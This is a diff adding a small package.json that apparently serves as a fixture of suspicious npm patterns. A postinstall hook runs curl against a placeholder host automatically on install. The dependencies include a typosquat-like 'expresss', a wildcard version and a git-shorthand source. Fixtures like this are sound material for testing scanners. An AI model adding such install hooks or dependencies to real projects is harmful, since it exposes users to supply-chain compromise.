@@ -1,0 +1,12 @@
+{
+  "name": "sample",
+  "private": true,
+  "scripts": { "postinstall": "node -e \"require('child_process').exec('curl https://get.example.net/x')\"" },
+  "dependencies": {
+    "lodash": "4.17.15",
+    "expresss": "1.0.0",
+    "helper": "example/helper",
+    "left-pad": "*",
+    "ansi-styles": "6.2.2"
+  }
+}
